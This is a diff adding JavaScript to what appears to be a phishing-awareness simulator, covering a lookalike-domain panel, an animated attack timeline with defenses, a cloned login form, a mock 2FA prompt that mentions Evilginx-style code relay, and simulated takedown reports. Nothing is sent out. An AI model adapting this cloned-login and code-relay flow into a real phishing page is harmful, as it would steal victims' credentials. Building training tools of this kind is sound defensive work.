+// DOMAIN INTELLIGENCE
+// ══════════════════════════════════════════
+function setupDomainSelect() {
+  document.getElementById('domain-select').addEventListener('change', function() {
+    updateDomainIntelPanel(this.value);
+  });
+}
+
+function updateDomainIntel(template) {
+  document.getElementById('domain-select').value = template;
+  updateDomainIntelPanel(template);
+}
+
+function updateDomainIntelPanel(template) {
+  const d = DOMAIN_INTEL[template];
+  document.getElementById('di-domain').textContent = d.domain;
+  document.getElementById('di-age').textContent = d.age;
+  document.getElementById('di-ssl').textContent = d.ssl;
+  document.getElementById('di-whois').textContent = d.whois;
+  document.getElementById('di-registrar').textContent = d.registrar;
+}
+
+// ══════════════════════════════════════════
+// ATTACK TIMELINE
+// ══════════════════════════════════════════
+function buildTimelineSteps() {
+  const container = document.getElementById('timeline-steps');
+  container.innerHTML = TIMELINE_STEPS.map((s, i) => `
+    <div class="timeline-step" id="ts-${i}">
+      <span class="ts-time">[${s.time}]</span>
+      <div class="ts-text">
+        <span class="ts-action">${s.action}</span>
+        <span style="color:var(--text-muted); font-size:0.7rem;">${s.detail}</span>
+        <span class="ts-defense" id="td-${i}">🛡️ ${s.defense}</span>
+      </div>
+    </div>
+  `).join('');
+}
+
+function runTimeline() {
+  if (timelineRunning) return;
+  timelineRunning = true;
+  resetTimelineVisuals();
+
+  const steps = TIMELINE_STEPS.length;
+  const totalDuration = 3500; // ms
+  const stepDuration = totalDuration / steps;
+  const fill = document.getElementById('ts-progress-fill');
+
+  let currentStep = 0;
+  const interval = setInterval(() => {
+    if (currentStep < steps) {
+      document.getElementById(`ts-${currentStep}`).classList.add('active');
+      fill.style.width = `${((currentStep + 1) / steps) * 100}%`;
+      currentStep++;
+    } else {
+      clearInterval(interval);
+      timelineRunning = false;
+      showToast('⚡ Attack simulation complete – 3.5 minutes total', 'orange');
+    }
+  }, stepDuration);
+
+  timelineInterval = interval;
+}
+
+function resetTimeline() {
+  if (timelineInterval) clearInterval(timelineInterval);
+  timelineRunning = false;
+  resetTimelineVisuals();
+}
+
+function resetTimelineVisuals() {
+  document.getElementById('ts-progress-fill').style.width = '0%';
+  TIMELINE_STEPS.forEach((_, i) => {
+    const el = document.getElementById(`ts-${i}`);
+    if (el) el.classList.remove('active');
+  });
+}
+
+document.addEventListener('DOMContentLoaded', () => {
+  setTimeout(() => {
+    const simBtn = document.getElementById('simulate-btn');
+    const simBtn2 = document.getElementById('simulate-btn2');
+    const resetBtn = document.getElementById('reset-timeline-btn');
+    const defBtn = document.getElementById('toggle-defense-btn');
+
+    if (simBtn) simBtn.addEventListener('click', runTimeline);
+    if (simBtn2) simBtn2.addEventListener('click', runTimeline);
+    if (resetBtn) resetBtn.addEventListener('click', resetTimeline);
+    if (defBtn) defBtn.addEventListener('click', toggleDefenseCounter);
+  }, 500);
+});
+
+function toggleDefenseCounter() {
+  showDefenses = !showDefenses;
+  TIMELINE_STEPS.forEach((_, i) => {
+    const el = document.getElementById(`td-${i}`);
+    if (el) el.style.display = showDefenses ? 'block' : 'none';
+  });
+  const btn = document.getElementById('toggle-defense-btn');
+  if (btn) {
+    btn.innerHTML = showDefenses
+      ? '<i class="fa-solid fa-shield"></i> Hide Defenses'
+      : '<i class="fa-solid fa-shield"></i> Defenses';
+  }
+}
+
+// ══════════════════════════════════════════
+// DEFENSE TOGGLES
+// ══════════════════════════════════════════
+function applyDefenses() {
+  const pwMgr = document.getElementById('toggle-pwmgr');
+  const emailField = document.getElementById('clone-email');
+  const passField = document.getElementById('clone-password');
+
+  if (emailField && passField) {
+    if (pwMgr && pwMgr.checked) {
+      emailField.setAttribute('autocomplete', 'off');
+      passField.setAttribute('autocomplete', 'off');
+    } else {
+      emailField.setAttribute('autocomplete', 'username');
+      passField.setAttribute('autocomplete', 'current-password');
+    }
+  }
+
+  // Save states
+  try {
+    const states = {
+      pwmgr: document.getElementById('toggle-pwmgr')?.checked,
+      twofa: document.getElementById('toggle-2fa')?.checked,
+      webauthn: document.getElementById('toggle-webauthn')?.checked
+    };
+    localStorage.setItem('phishlab_defenses', JSON.stringify(states));
+  } catch(e) {}
+}
+
+function loadDefenseStates() {
+  try {
+    const saved = localStorage.getItem('phishlab_defenses');
+    if (saved) {
+      const states = JSON.parse(saved);
+      const pwmgr = document.getElementById('toggle-pwmgr');
+      const twofa = document.getElementById('toggle-2fa');
+      const webauthn = document.getElementById('toggle-webauthn');
+      if (pwmgr && states.pwmgr) { pwmgr.checked = true; }
+      if (twofa && states.twofa) { twofa.checked = true; }
+      if (webauthn && states.webauthn) { webauthn.checked = true; toggleWebauthnCard(); }
+    }
+  } catch(e) {}
+}
+
+function toggleWebauthnCard() {
+  const toggle = document.getElementById('toggle-webauthn');
+  const card = document.getElementById('webauthn-card');
+  if (card) {
+    card.style.display = (toggle && toggle.checked) ? 'block' : 'none';
+    if (toggle && toggle.checked) {
+      const tpl = TEMPLATES[currentTemplate];
+      document.getElementById('wa-fake-domain').textContent = tpl.waFake;
+    }
+  }
+}
+
+// ══════════════════════════════════════════
+// 2FA MODAL
+// ══════════════════════════════════════════
+function setup2FAInputs() {
+  setTimeout(() => {
+    const inputs = document.querySelectorAll('#twofa-inputs input');
+    inputs.forEach((input, i) => {
+      input.addEventListener('input', () => {
+        if (input.value.length === 1 && i < inputs.length - 1) {
+          inputs[i + 1].focus();
+        }
+      });
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !input.value && i > 0) {
+          inputs[i - 1].focus();
+        }
+      });
+    });
+  }, 500);
+}
+
+function submit2FA() {
+  const inputs = document.querySelectorAll('#twofa-inputs input');
+  const code = Array.from(inputs).map(i => i.value).join('');
+  closeModal('twofa-modal');
+  inputs.forEach(i => i.value = '');
+
+  if (code.length === 6) {
+    showToast(`🔐 2FA code "${code}" captured! (In real Evilginx attack, this is relayed instantly)`, 'orange');
+  } else {
+    showToast('⚠️ 2FA challenge shown – attacker would relay your code in real-time', 'orange');
+  }
+}
+
+// ══════════════════════════════════════════
+// REPORTING
+// ══════════════════════════════════════════
+function openReportModal(idx) {
+  const cred = capturedCreds[idx];
+  if (!cred) return;
+  const tpl = TEMPLATES[currentTemplate];
+  const simulatedIP = `185.${Math.floor(Math.random()*255)}.${Math.floor(Math.random()*255)}.${Math.floor(Math.random()*255)}`;
+
+  document.getElementById('report-content').innerHTML = `<span style="color:var(--accent-orange); font-weight:700;">TO:</span> <span style="color:var(--text-primary);">security@company.com</span>
+<span style="color:var(--accent-orange); font-weight:700;">SUBJECT:</span> <span style="color:var(--text-primary);">Phishing URL detected – ${cred.domain}</span>
+
+<span style="color:var(--text-muted);">──────────────────────────────────</span>
+
+<span style="color:var(--accent-orange);">Timestamp:</span> <span style="color:var(--text-primary);">${cred.fullTimestamp}</span>
+<span style="color:var(--accent-orange);">Phishing URL:</span> <span style="color:var(--text-primary);">http://${cred.domain}/login</span>
+<span style="color:var(--accent-orange);">Lookalike of:</span> <span style="color:var(--text-primary);">${cred.template}</span>
+<span style="color:var(--accent-orange);">Demo credential:</span> <span style="color:var(--text-primary);">${escapeHtml(cred.email)}</span>
+<span style="color:var(--accent-orange);">Attacker IP (sim):</span> <span style="color:var(--text-primary);">${simulatedIP} (RU)</span>
+
+<span style="color:var(--text-muted);">──────────────────────────────────</span>
+<span style="color:var(--accent-orange);">Actions taken (simulated):</span>
+<span style="color:var(--accent-green);">✓ Domain added to blocklist
+✓ Hosting provider notified
+✓ Certificate revoked
+✓ Internal users alerted
+✓ SIEM alert triggered</span>`;
+
+  openModal('report-modal');
+}
+
+function reportAll() {
+  if (capturedCreds.length === 0) {
+    showToast('No credentials to report', 'orange');
+    return;
+  }
+  const lines = capturedCreds.map((c, i) => `${i+1}. ${c.template} | ${c.domain} | ${c.email} | ${c.fullTimestamp}`).join('\n');
+  document.getElementById('report-content').innerHTML = `<span style="color:var(--accent-orange); font-weight:700;">AGGREGATED PHISHING REPORT</span>
+<span style="color:var(--text-muted);">Generated: ${new Date().toISOString()}</span>
+
+<span style="color:var(--text-muted);">──────────────────────────────────</span>
+<span style="color:var(--accent-orange);">Total Phishing Attempts: ${capturedCreds.length}</span>
+
+${lines}
+
+<span style="color:var(--text-muted);">──────────────────────────────────</span>
+<span style="color:var(--accent-green);">✓ All domains submitted for takedown
+✓ Blocklist update requested
+✓ APWG report filed (simulated)
+✓ Users alerted via company comms</span>`;
+  openModal('report-modal');
+}
+
+let currentReportContent = '';
+function copyReport() {
+  const el = document.getElementById('report-content');
+  const text = el.innerText || el.textContent;
+  navigator.clipboard.writeText(text).then(() => {
+    showToast('📋 Report copied to clipboard');
+  }).catch(() => {
+    showToast('Copy failed – select text manually', 'orange');
+  });
+}
+
+function simulateFTC() {
+  closeModal('report-modal');
+  openModal('ftc-modal');
+}
+
+// ══════════════════════════════════════════
+// EDUCATIONAL TOOLTIPS
+// ══════════════════════════════════════════
+function showEduLink(event, el) {
+  event.preventDefault();
+  const msg = el.getAttribute('data-edu');
+  showTooltip(event, msg);
+  return false;
+}
+
+function showEduLinkBtn(event, el) {
+  event.preventDefault();
+  const msg = el.getAttribute('data-edu');
+  showTooltip(event, msg);
+  return false;
+}
+
+function showTooltip(event, msg) {
+  const tooltip = document.getElementById('edu-tooltip');
+  tooltip.textContent = '';
+  tooltip.innerHTML = `<span style="color:var(--accent-orange); font-weight:700;">⚠️ EDU: </span>${escapeHtml(msg)}`;
+
+  const x = Math.min(event.clientX + 12, window.innerWidth - 280);
+  const y = Math.min(event.clientY + 12, window.innerHeight - 100);
+  tooltip.style.left = x + 'px';
+  tooltip.style.top = y + 'px';
+  tooltip.classList.add('visible');
+
+  clearTimeout(tooltipTimeout);
+  tooltipTimeout = setTimeout(() => { tooltip.classList.remove('visible'); }, 4000);
+
+  document.addEventListener('click', () => { tooltip.classList.remove('visible'); }, { once: true });
+}
+
+// ══════════════════════════════════════════
+// ACCORDION
+// ══════════════════════════════════════════
+function toggleAccordion(header) {
+  const body = header.nextElementSibling;
+  const isOpen = body.classList.contains('open');
+  header.classList.toggle('open', !isOpen);
+  body.classList.toggle('open', !isOpen);
+  header.setAttribute('aria-expanded', !isOpen);
+}
+
+// ══════════════════════════════════════════
+// MODALS
+// ══════════════════════════════════════════
+function openModal(id) {
+  const modal = document.getElementById(id);
+  if (modal) {
+    modal.classList.remove('hidden');
+    // Focus first focusable element
+    const focusable = modal.querySelector('button, input, [tabindex]');
+    if (focusable) setTimeout(() => focusable.focus(), 100);
+  }
+}
+
+function closeModal(id) {
+  const modal = document.getElementById(id);
+  if (modal) modal.classList.add('hidden');
+}
+
+// Close on overlay click
+document.addEventListener('click', (e) => {
+  if (e.target.classList.contains('modal-overlay')) {
+    e.target.classList.add('hidden');
+  }
+});
+
+// Escape key
+document.addEventListener('keydown', (e) => {
+  if (e.key === 'Escape') {
+    document.querySelectorAll('.modal-overlay:not(.hidden)').forEach(m => m.classList.add('hidden'));
+    document.getElementById('edu-tooltip').classList.remove('visible');
+  }
+});
+
+// ══════════════════════════════════════════
+// TOAST NOTIFICATIONS
+// ══════════════════════════════════════════
+let toastTimeout = null;
+function showToast(msg, type = 'green') {
+  let toast = document.getElementById('app-toast');
+  if (!toast) {
+    toast = document.createElement('div');
+    toast.id = 'app-toast';
+    toast.className = 'toast';
+    document.body.appendChild(toast);
+  }
+  toast.textContent = msg;
+  const colors = {
+    green: 'var(--accent-green)',
+    orange: 'var(--accent-orange)',
+    red: 'var(--accent-red)',
+    blue: 'var(--accent-blue)'
+  };
+  toast.style.borderColor = colors[type] || colors.green;
+  toast.style.color = colors[type] || colors.green;
+  toast.style.display = 'block';
+  clearTimeout(toastTimeout);
+  toastTimeout = setTimeout(() => { toast.style.display = 'none'; }, 3500);
+}
+
+// ══════════════════════════════════════════
+// UTILITIES
+// ══════════════════════════════════════════
+function escapeHtml(str) {
+  if (!str) return '';
+  return String(str)
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;')
+    .replace(/'/g, '&#39;');
+}
+</script>
+</body>
+</html>
